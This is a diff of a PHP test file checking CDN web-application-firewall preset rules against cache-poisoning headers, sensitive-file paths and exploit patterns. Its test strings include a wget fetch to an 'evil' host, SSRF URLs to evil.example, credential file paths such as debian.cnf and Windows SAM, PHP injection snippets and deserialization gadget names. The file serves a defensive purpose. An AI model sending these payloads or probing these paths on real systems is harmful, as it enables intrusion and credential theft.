@@ -614,6 +614,19 @@ ext_check('CDN 边缘校验 X-Forwarded-Proto 非法协议值并聚合到已有�
 		&& $cdnOrigDomain['models']['acl_header']['header'] === 'X-Original-Domain'
 		&& intval($cdnOrigDomain['models']['acl_header']['regex']) === 1
 		&& $cdnOrigDomain['models']['acl_header']['val'] === '.*');
+	$cdnEnvoyOrig = isset($edgeChains['secpreset_cdn_poison_xenvoyorig_v1']) ? $edgeChains['secpreset_cdn_poison_xenvoyorig_v1'] : null;
+	$cdnOrigReqUri = isset($edgeChains['secpreset_cdn_poison_xorigrequri_v1']) ? $edgeChains['secpreset_cdn_poison_xorigrequri_v1'] : null;
+	ext_check('CDN 边缘拒绝 X-Envoy-Original-Path 与 X-Original-Request-URI 覆盖污染头',
+		is_array($cdnEnvoyOrig) && $cdnEnvoyOrig['table'] === '!sec_cdn_edge'
+		&& $cdnEnvoyOrig['arr']['action'] === 'deny'
+		&& $cdnEnvoyOrig['models']['acl_header']['header'] === 'X-Envoy-Original-Path'
+		&& intval($cdnEnvoyOrig['models']['acl_header']['regex']) === 1
+		&& $cdnEnvoyOrig['models']['acl_header']['val'] === '.*'
+		&& is_array($cdnOrigReqUri) && $cdnOrigReqUri['table'] === '!sec_cdn_edge'
+		&& $cdnOrigReqUri['arr']['action'] === 'deny'
+		&& $cdnOrigReqUri['models']['acl_header']['header'] === 'X-Original-Request-URI'
+		&& intval($cdnOrigReqUri['models']['acl_header']['regex']) === 1
+		&& $cdnOrigReqUri['models']['acl_header']['val'] === '.*');
 	$cdnXhost = isset($edgeChains['secpreset_cdn_poison_xhost_v1']) ? $edgeChains['secpreset_cdn_poison_xhost_v1'] : null;
 	$cdnXhostRe = is_array($cdnXhost) && isset($cdnXhost['models']['acl_header#allow']['val'])
 		? '~' . $cdnXhost['models']['acl_header#allow']['val'] . '~i' : '';
@@ -812,6 +825,20 @@ ext_check('CDN 边缘校验 X-Forwarded-Proto 非法协议值并聚合到已有�
 		&& preg_match($cdnPathsRe, '/composer.json') === 1
 		&& preg_match($cdnPathsRe, '/actuator/env') === 1
 		&& preg_match($cdnPathsRe, '/index.php') === 0);
+ext_check('CDN 边缘路径扩展拦截 DB/SSH/Web 服务器配置与 Actuator 高危端点',
+	$cdnPathsRe !== ''
+	&& preg_match($cdnPathsRe, '/my.cnf') === 1
+	&& preg_match($cdnPathsRe, '/redis.conf') === 1
+	&& preg_match($cdnPathsRe, '/sshd_config') === 1
+	&& preg_match($cdnPathsRe, '/apache2.conf') === 1
+	&& preg_match($cdnPathsRe, '/pg_hba.conf') === 1
+	&& preg_match($cdnPathsRe, '/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php') === 1
+	&& preg_match($cdnPathsRe, '/actuator/gateway/routes') === 1
+	&& preg_match($cdnPathsRe, '/actuator/shutdown') === 1
+	&& preg_match($cdnPathsRe, '/actuator/logfile') === 1
+	&& preg_match($cdnPathsRe, '/nginx_status') === 1
+	&& preg_match($cdnPathsRe, '/fpm-status') === 1
+	&& preg_match($cdnPathsRe, '/normal/file.txt') === 0);
 ext_check('CDN 边缘路径规则扩展拦截依赖清单/CI 配置/phpinfo 与 CRLF 编码',
 	$cdnPathsRe !== ''
 	&& strpos($cdnPaths, 'phpinfo') !== false
@@ -1103,6 +1130,21 @@ ext_check('CDN 边缘上传拦截 web.config 尾点/ADS 变体',
 		&& preg_match($cdnExploitRe, 'php://filter/resource=x') === 1
 		&& preg_match($cdnExploitRe, ';wget http://evil/a') === 1
 		&& preg_match($cdnExploitRe, 'normal-value') === 0);
+	$cdnExploitName = isset($edgeChains['secpreset_cdn_exploit_name_v1']) ? $edgeChains['secpreset_cdn_exploit_name_v1'] : null;
+	$cdnExploitXff = isset($edgeChains['secpreset_cdn_exploit_xff_v1']) ? $edgeChains['secpreset_cdn_exploit_xff_v1'] : null;
+	ext_check('CDN 边缘漏洞利用扫描扩展参数名与 X-Forwarded-For 头',
+		is_array($cdnExploitName) && $cdnExploitName['table'] === '!sec_cdn_edge'
+		&& $cdnExploitName['arr']['action'] === 'deny'
+		&& isset($cdnExploitName['models']['acl_reg_param'])
+		&& $cdnExploitName['models']['acl_reg_param']['param'] === $cdnExploitVal
+		&& intval($cdnExploitName['models']['acl_reg_param']['nc']) === 1
+		&& is_array($cdnExploitXff) && $cdnExploitXff['table'] === '!sec_cdn_edge'
+		&& $cdnExploitXff['arr']['action'] === 'deny'
+		&& isset($cdnExploitXff['models']['acl_header'])
+		&& $cdnExploitXff['models']['acl_header']['header'] === 'X-Forwarded-For'
+		&& intval($cdnExploitXff['models']['acl_header']['regex']) === 1
+		&& intval($cdnExploitXff['models']['acl_header']['nc']) === 1
+		&& $cdnExploitXff['models']['acl_header']['val'] === $cdnExploitVal);
 ext_check('CDN 漏洞利用规则同步扩展 Spring4Shell/Struts2/Shellshock/云元数据',
 	$cdnExploitRe !== ''
 	&& strpos($cdnExploitVal, 'class\.module\.classLoader') !== false
@@ -1416,6 +1458,35 @@ ext_check('CDN 漏洞利用规则同步覆盖 ssh_host 私钥/ssl private 与 Co
 	&& preg_match($cdnExploitRe, 'ConvertedClosure') === 1
 	&& preg_match($cdnExploitRe, 'SerializableTypeWrapper') === 1
 	&& preg_match($cdnExploitRe, 'normal-value') === 0);
+ext_check('CDN 漏洞利用规则同步覆盖 SSH/DB/Web 服务器配置、proc/net 与 Windows SAM 敏感文件',
+	$cdnExploitVal !== ''
+	&& preg_match($cdnExploitRe, '/etc/ssh/sshd_config') === 1
+	&& preg_match($cdnExploitRe, '/etc/mysql/debian.cnf') === 1
+	&& preg_match($cdnExploitRe, '/etc/redis/redis.conf') === 1
+	&& preg_match($cdnExploitRe, '/etc/nginx/nginx.conf') === 1
+	&& preg_match($cdnExploitRe, '/etc/postgresql/15/main/pg_hba.conf') === 1
+	&& preg_match($cdnExploitRe, '/proc/net/arp') === 1
+	&& preg_match($cdnExploitRe, '/proc/net/route') === 1
+	&& preg_match($cdnExploitRe, 'C:/Windows/System32/config/SAM') === 1
+	&& preg_match($cdnExploitRe, 'normal-value') === 0);
+ext_check('CDN 漏洞利用规则同步覆盖动态 include/call_user_func/base64_decode 与反序列化 gadget',
+	$cdnExploitVal !== ''
+	&& preg_match($cdnExploitRe, 'include($_GET[x])') === 1
+	&& preg_match($cdnExploitRe, 'require_once($_POST[x])') === 1
+	&& preg_match($cdnExploitRe, 'call_user_func($_REQUEST[cmd])') === 1
+	&& preg_match($cdnExploitRe, 'base64_decode($_COOKIE[x])') === 1
+	&& preg_match($cdnExploitRe, 'BadAttributeValueExpException') === 1
+	&& preg_match($cdnExploitRe, 'SignedObject') === 1
+	&& preg_match($cdnExploitRe, 'ToStringBean') === 1
+	&& preg_match($cdnExploitRe, 'PoolBackedDataSource') === 1
+	&& preg_match($cdnExploitRe, 'normal-value') === 0);
+ext_check('CDN 漏洞利用规则同步覆盖 tftp/jar/netdoc/telnet SSRF 协议',
+	$cdnExploitVal !== ''
+	&& preg_match($cdnExploitRe, 'tftp://evil.example/x') === 1
+	&& preg_match($cdnExploitRe, 'jar:http://evil.example/x!/') === 1
+	&& preg_match($cdnExploitRe, 'netdoc://fileserver/share') === 1
+	&& preg_match($cdnExploitRe, 'telnet://evil.example/') === 1
+	&& preg_match($cdnExploitRe, 'normal-value') === 0);
 	$respMount = null;
 	$respTable = false;
 	foreach ($GLOBALS['ext_edge_calls'] as $call) {
@@ -1536,6 +1607,16 @@ ext_check('CDN 全局响应链剥离 X-Cache/X-Cache-Lookup/X-Proxy-Cache/X-Fast
 	&& $edgeHardChain['models']['mark_remove_header#xcachelookup']['attr'] === 'X-Cache-Lookup'
 	&& $edgeHardChain['models']['mark_remove_header#proxycache']['attr'] === 'X-Proxy-Cache'
 	&& $edgeHardChain['models']['mark_remove_header#fastcgicache']['attr'] === 'X-FastCGI-Cache');
+ext_check('CDN 全局响应链剥离 X-Cache-Status/X-Cache-Key/X-Cache-Hits/X-Upstream/X-Upstream-Addr 拓扑头',
+	is_array($edgeHardChain)
+	&& isset($edgeHardChain['models']['mark_remove_header#xcachestatus'], $edgeHardChain['models']['mark_remove_header#xcachekey'],
+		$edgeHardChain['models']['mark_remove_header#xcachehits'], $edgeHardChain['models']['mark_remove_header#xupstream'],
+		$edgeHardChain['models']['mark_remove_header#xupstreamaddr'])
+	&& $edgeHardChain['models']['mark_remove_header#xcachestatus']['attr'] === 'X-Cache-Status'
+	&& $edgeHardChain['models']['mark_remove_header#xcachekey']['attr'] === 'X-Cache-Key'
+	&& $edgeHardChain['models']['mark_remove_header#xcachehits']['attr'] === 'X-Cache-Hits'
+	&& $edgeHardChain['models']['mark_remove_header#xupstream']['attr'] === 'X-Upstream'
+	&& $edgeHardChain['models']['mark_remove_header#xupstreamaddr']['attr'] === 'X-Upstream-Addr');
 	ext_check('CDN 边缘预设写入版本标记用于后续升级迁移',
 		isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v1']));
 	$cdnFpMeta = method_exists($cdn, 'rulesMetaName') ? strval($cdn->rulesMetaName()) : '';
@@ -1794,6 +1875,15 @@ ext_check('安全页文案说明 ssh_host/ssl private/ConvertedClosure 与 X-Ori
 	&& strpos($tpl, 'SerializableTypeWrapper') !== false
 	&& strpos($tpl, 'X-Original-Domain') !== false
 	&& strpos($tpl, 'X-Cache-Lookup') !== false);
+ext_check('安全页文案说明 X-Envoy-Original-Path/X-Original-Request-URI/缓存拓扑头与新增暴露项',
+	strpos($tpl, 'X-Envoy-Original-Path') !== false
+	&& strpos($tpl, 'X-Original-Request-URI') !== false
+	&& strpos($tpl, 'X-Cache-Status') !== false
+	&& strpos($tpl, 'X-Upstream-Addr') !== false
+	&& strpos($tpl, 'sshd_config') !== false
+	&& strpos($tpl, 'actuator/gateway') !== false
+	&& strpos($tpl, 'BadAttributeValueExpException') !== false
+	&& strpos($tpl, 'tftp://') !== false);
 $bindApi = (string) @file_get_contents($web . '/framework/api/bind.api.php');
 ext_check('BIND 生成器接入预设渲染与在线应用（含校验/重载）',
 	strpos($bindApi, 'public function renderNamedConf') !== false
